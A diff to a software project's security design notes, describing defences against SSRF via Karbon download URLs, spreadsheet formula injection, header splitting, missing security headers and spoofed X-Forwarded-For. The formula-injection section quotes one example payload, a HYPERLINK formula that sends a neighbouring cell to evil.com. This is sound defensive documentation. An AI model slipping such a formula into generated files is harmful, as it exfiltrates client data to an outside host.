@@ -82,12 +82,111 @@ mixed in with a valid one, and a deactivated user are all rejected.
 - Storage is content-addressed by SHA-256, so the stored object can be verified against
   the hash recorded in the audit trail.
 - Uploads are size-limited (50 MB default) and MIME-allowlisted; rejections are audited.
+- **The declared content type is treated as a claim, not a fact.** `check_content` in
+  `app/storage/base.py` reads the leading bytes: an executable or script signature is
+  refused under any label, and a signature that contradicts the declared type (a PDF sent
+  as an image) is refused too. It deliberately does not demand that every file prove what
+  it is — a CSV has no magic bytes and never will — so it refuses the shapes that are never
+  a client document rather than accepting only the ones it recognises.
 - The local backend resolves every key and refuses anything that escapes the storage
   root; key segments are sanitised before that as a first layer.
 - Downloads are audited individually (`document.read`).
 - Deletion purges the bytes and keeps a tombstone plus the audit event — spec item 12
   requires the record of deletion to survive the deletion.
 - Document contents never enter the audit log; only metadata does.
+
+## Hostile input, and where it gets in
+
+Everything above is about who is allowed to do what. This section is about the data itself.
+Client documents, Karbon API responses and model output are all *untrusted input* — a bank
+statement is a file somebody else wrote — and each of the following is a place where that
+input reached something that would act on it.
+
+### Karbon URLs are not followed off-host
+
+A Karbon document record carries a `DownloadUrl`, and every request this application makes
+to Karbon carries the firm's Application ID and Access Key. Following that URL wherever it
+points means anything that can influence a Karbon record can point an *authenticated*
+request anywhere — at an attacker's server, which then holds the firm's credentials, or at
+`169.254.169.254`, Redis or the database, which the attacker cannot reach but this
+application can. That is server-side request forgery with a credential leak attached.
+
+`KarbonClient._resolve_url` resolves relative paths against the configured base URL and
+refuses any absolute URL whose host is not the Karbon API host or a sibling of the same
+registrable domain (so a CDN like `files.karbonhq.com` works). The suffix match is anchored
+on a dot, so `evil-karbonhq.com` does not pass as a subdomain of `karbonhq.com`.
+`KARBON_ALLOWED_DOWNLOAD_HOSTS` overrides the derivation when a tenant serves documents
+from another domain, or when the TLD has more than two labels.
+
+Redirects are followed by hand rather than by `httpx`, with `follow_redirects=False`
+everywhere and the host re-checked on every hop, because otherwise a single open redirect
+anywhere in Karbon's infrastructure would bounce the credentials to whoever found it. A
+plaintext `http://` URL is refused even when the host is right.
+
+A refused URL is logged as an error and the download returns nothing. One hostile document
+does not stop the sync for every other client.
+
+### Spreadsheet cells cannot become formulas
+
+The generated workbook is full of text that started outside the firm: payee references from
+bank statements, account names the model derived from them, filenames the client chose. An
+accountant opens it in Excel, which treats a leading `=`, `+`, `-` or `@` as code. A memo of
+`=HYPERLINK("https://evil.com/?d="&B2,"Invoice")` becomes a live link that exfiltrates the
+cell next to it when clicked.
+
+`app/output/safe_text.py` prefixes any such string with an apostrophe, which Excel reads as
+"this is text". It is applied as a single sweep over the finished workbook in
+`_neutralise_formulas` rather than at each of the hundred write sites, because one of those
+sites would eventually be added without it. Numbers and dates are untouched — a blanket
+prefix would turn every amount in the package into a string.
+
+The `=SUM()` formulas the workbook used to emit were replaced with values computed in
+`Decimal`, so no cell in the output is a formula and the sweep has nothing to make an
+exception for. That is also the more honest record: a live formula would recompute if
+someone edited a cell, silently changing what the file says was prepared.
+
+The same treatment is applied to the audit CSV export, which is the other file this system
+hands someone to open in Excel — audit summaries quote filenames, so it is the same attack
+with a different delivery route.
+
+### Filenames cannot break out of a header
+
+Filenames come from uploads and from Karbon, and they went straight into
+`Content-Disposition`. A quote ends the quoted string early; a CR or LF splits the response
+in two and the attacker chooses the second set of headers and the body after it.
+
+`app/core/http.py::content_disposition` emits an ASCII `filename=` reduced to a safe
+character set and length, plus an RFC 5987 `filename*=UTF-8''…` so a statement called
+`Ríos-2025.pdf` still downloads under its own name. Every download endpoint goes through it.
+
+### Security headers on every response
+
+Set in one middleware in `app/main.py` rather than per route, because the response that
+matters most is the one nobody remembered to think about: `X-Content-Type-Options:
+nosniff` (a stored file served as text must not be sniffed as HTML and run in the user's
+session), `X-Frame-Options: DENY` and a `frame-ancestors 'none'` CSP (the dashboard's
+buttons approve financial work and delete client records — it has no business being
+framed), `Referrer-Policy: no-referrer` (dashboard URLs contain client and run
+identifiers), and a `Permissions-Policy` turning off device APIs the app never uses. HSTS
+is added in production only; sending it from a local `http://` dev server would pin a
+developer's browser to https on localhost.
+
+These do not replace anything else here. They are the cheap layer that limits what a
+mistake elsewhere can become.
+
+### X-Forwarded-For cannot rotate an identity
+
+The login limiter counts failures per email *and* per IP, and the per-IP half is the only
+one that catches a password spray — one common password against many accounts never trips a
+per-email limit. `X-Forwarded-For` is set by whoever is talking to us, so believing it
+unconditionally hands an attacker a fresh address on every request and the per-IP limit
+never fires.
+
+`client_ip` believes the header only when `TRUST_PROXY_HEADERS` says a proxy is in front
+(true behind Railway's router, which is the normal deployment; set it false if the app is
+ever reachable directly). It takes the **rightmost** entry, not the leftmost: a proxy
+appends the address it saw, so the last value is the one our own infrastructure added and
+everything to the left of it is what the client claimed.
 
 ## Sending client data to the AI provider
 
@@ -209,7 +308,8 @@ Every phase in the roadmap is built, so these are open items rather than schedul
 
 | Gap | Where it stands |
 |---|---|
-| Virus and malware scanning | Uploads are MIME-allowlisted and size-capped, but nothing inspects their contents. Worth adding before a client can upload into a shared tenant. |
+| Virus and malware scanning | Uploads are MIME-allowlisted, size-capped, and refused outright if their bytes are an executable or a script. That is not virus scanning — a malicious macro in a genuine `.xlsx` passes all of it. Worth adding a real scanner before a client can upload into a shared tenant. |
+| Rate limiting beyond login | Only `/api/auth/login` is throttled. An authenticated user can call any other endpoint as fast as they like. That is a resource concern rather than a data-exposure one, since every other endpoint requires a session and enforces a role. |
 | Automatic retention expiry | Deletion is on request. Nothing ages data out on its own, so a firm with a stated retention period has to enforce it by hand. |
 | Firm-wide rule text | A firm-wide rule's match text is written by a reviewer looking at one client's transactions, so it can carry that client's detail into every other client's prompt. Admin approval is the control; a reviewer approving one should read it with that in mind. |
 | Optional MFA | Spec item 7 lists it as a later addition. Not built. |
